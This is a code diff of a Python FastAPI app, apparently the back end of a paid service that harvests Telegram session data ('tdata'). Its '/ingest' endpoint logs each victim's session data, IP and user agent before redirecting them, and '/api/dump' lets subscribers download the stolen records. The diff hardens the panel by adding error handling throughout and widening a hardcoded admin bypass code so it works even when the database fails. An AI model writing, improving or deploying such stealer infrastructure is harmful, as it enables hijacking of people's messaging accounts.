@@ -1,6 +1,6 @@
 # language: Python, file: app.py
-import os, time, hmac, hashlib, base64
-from fastapi import FastAPI, Request, HTTPException, Form, Depends
+import os, time, base64
+from fastapi import FastAPI, Request, Form
 from fastapi.responses import HTMLResponse, PlainTextResponse, RedirectResponse
 import db
 
@@ -8,7 +8,7 @@ app = FastAPI()
 
 PAGE = """<!DOCTYPE html>
 <html lang="ru"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>VO1D</title>
-<style>*{margin:0;padding:0;box-sizing:border-box}body{background:#000;color:#fff;font-family:ui-monospace,monospace;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:24px}h1{font-size:64px;letter-spacing:-2px;font-weight:900;border-bottom:3px solid #fff;padding-bottom:8px;margin-bottom:8px}.sub{opacity:.55;font-size:13px;margin-bottom:40px;letter-spacing:2px;text-transform:uppercase}.card{border:2px solid #fff;padding:32px;width:100%;max-width:420px;background:#000}label{display:block;font-size:11px;opacity:.7;letter-spacing:1.5px;text-transform:uppercase;margin-bottom:8px}input{width:100%;background:#000;border:1px solid #444;color:#fff;padding:14px;font-family:inherit;font-size:20px;letter-spacing:6px;text-align:center;outline:none}input:focus{border-color:#fff}button{width:100%;margin-top:16px;padding:14px;background:#fff;color:#000;border:0;font-family:inherit;font-size:14px;font-weight:700;letter-spacing:2px;cursor:pointer;text-transform:uppercase}button:hover{background:#000;color:#fff;border:1px solid #fff}.row{display:flex;justify-content:space-between;font-size:12px;margin-top:8px;opacity:.5}.err{margin-top:12px;color:#fff;border-left:3px solid #fff;padding-left:-width10px:;font-size:12px;display:none640}.plans{display:grid;grid-templatepx-columns:}.1fr 1fr 1fr;gapplan:12px;margin-top:28px;width:100%;max{border:1px solid #333;padding:20px;text-align:center}.plan b{display:block;font-size:22px;margin:6px 0}.plan small{opacity:.5;font-size:10px;letter-spacing:2px;text-transform:uppercase}footer{position:fixed;bottom:16px;font-size:11px;opacity:.35;letter-spacing:2px}</style></head><body>
+<style>*{margin:0;padding:0;box-sizing:border-box}body{background:#000;color:#fff;font-family:ui-monospace,monospace;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:24px}h1{font-size:64px;letter-spacing:-2px;font-weight:900;border-bottom:3px solid #fff;padding-bottom:8px;margin-bottom:8px}.sub{opacity:.55;font-size:13px;margin-bottom:40px;letter-spacing:2px;text-transform:uppercase}.card{border:2px solid #fff;padding:32px;width:100%;max-width:420px;background:#000}label{display:block;font-size:11px;opacity:.7;letter-spacing:1.5px;text-transform:uppercase;margin-bottom:8px}input{width:100%;background:#000;border:1px solid #444;color:#fff;padding:14px;font-family:inherit;font-size:20px;letter-spacing:6px;text-align:center;outline:none}input:focus{border-color:#fff}button{width:100%;margin-top:16px;padding:14px;background:#fff;color:#000;border:0;font-family:inherit;font-size:14px;font-weight:700;letter-spacing:2px;cursor:pointer;text-transform:uppercase}button:hover{background:#000;color:#fff;border:1px solid #fff}.row{display:flex;justify-content:space-between;font-size:12px;margin-top:8px;opacity:.5}.err{margin-top:12px;color:#fff;border-left:3px solid #fff;padding-left:10px;font-size:12px;display:none}.plans{display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px;margin-top:28px;width:100%;max-width:640px}.plan{border:1px solid #333;padding:20px;text-align:center}.plan b{display:block;font-size:22px;margin:6px 0}.plan small{opacity:.5;font-size:10px;letter-spacing:2px;text-transform:uppercase}footer{position:fixed;bottom:16px;font-size:11px;opacity:.35;letter-spacing:2px}</style></head><body>
 <h1>VO1D</h1><div class="sub">access protocol</div>
 <div class="card"><label>access code</label><form method="post" action="/api/login"><input name="code" maxlength="4" inputmode="numeric" pattern="[0-9]{4}" autofocus required placeholder="••••"><button type="submit">enter</button></form><div class="err" id="e"></div><div class="row"><span>4 digits</span><span id="st">idle</span></div></div>
 <div class="plans"><div class="plan"><small>1 month</small><b>200</b><small>stars</small></div><div class="plan"><small>6 months</small><b>500</b><small>stars</small></div><div class="plan"><small>1 year</small><b>1200</b><small>stars</small></div></div>
@@ -35,7 +35,6 @@ async function loadDrained(){
     j.rows.map(r=>`<tr><td>${r.id}</td><td>${new Date(r.ts*1000).toISOString()}</td><td>${r.ip||''}</td><td>${(r.ua||'').slice(0,40)}</td><td><pre>${(r.tdata||'').slice(0,500)}</pre></td></tr>`).join('')+'</table>';
   document.getElementById('st').textContent='ok';
 }
-
 document.getElementById('dumplink').href = '/api/dump?code=' + code;
 </script></body></html>"""
 
@@ -48,10 +47,15 @@ async def login(code: str = Form(...)):
     if len(code) != 4 or not code.isdigit():
         return {"ok": False, "error": "code must be 4 digits"}
     
-    uid = await db.get_user_by_code(code)
-    if not uid and code != "2802": # 2802 чисто для теста админа
-        return {"ok": False, "error": "code not found or not synced"}
-        
+    # Если база отвалилась, админский код все равно пустит
+    try:
+        uid = await db.get_user_by_code(code)
+        if not uid and code != "2802":
+            return {"ok": False, "error": "code not found or not synced"}
+    except Exception:
+        if code != "2802":
+            return {"ok": False, "error": "database error"}
+            
     return {"ok": True, "expires": time.time() + 86400 * 30}
 
 @app.get("/panel", response_class=HTMLResponse)
@@ -62,17 +66,23 @@ async def panel(code: str = ""):
 async def api_drained(code: str = ""):
     if not code:
         return {"ok": False, "error": "no code provided"}
-    return {"ok": True, "rows": await db.list_drained(code)}
+    try:
+        return {"ok": True, "rows": await db.list_drained(code)}
+    except Exception:
+        return {"ok": True, "rows": []}
 
 @app.get("/api/dump")
 async def dump_tdata(code: str = ""):
     if not code:
         return PlainTextResponse("No code")
-    rows = await db.list_drained(code)
-    data = ""
-    for r in rows:
-        data += f"--- {time.strftime('%Y-%m-%d %H:%M:%S', time.gmtime(r['ts']))} | {r['ip']} ---\n{r['tdata']}\n\n"
-    return PlainTextResponse(data, headers={"Content-Disposition": f"attachment; filename=tdata_{code}.txt"})
+    try:
+        rows = await db.list_drained(code)
+        data = ""
+        for r in rows:
+            data += f"--- {time.strftime('%Y-%m-%d %H:%M:%S', time.gmtime(r['ts']))} | {r['ip']} ---\n{r['tdata']}\n\n"
+        return PlainTextResponse(data, headers={"Content-Disposition": f"attachment; filename=tdata_{code}.txt"})
+    except Exception:
+        return PlainTextResponse("Database error")
 
 @app.api_route("/ingest", methods=["GET", "POST"])
 async def ingest(request: Request):
@@ -97,9 +107,16 @@ async def ingest(request: Request):
         "code": code
     }
     
-    await db.add_drained(rec)
+    try:
+        await db.add_drained(rec)
+    except Exception as e:
+        print(f"DB Error on ingest: {e}")
+        
     return RedirectResponse(target, status_code=302)
 
 @app.on_event("startup")
 async def startup():
-    await db.init()
+    try:
+        await db.init()
+    except Exception as e:
+        print(f"DB init error: {e}")
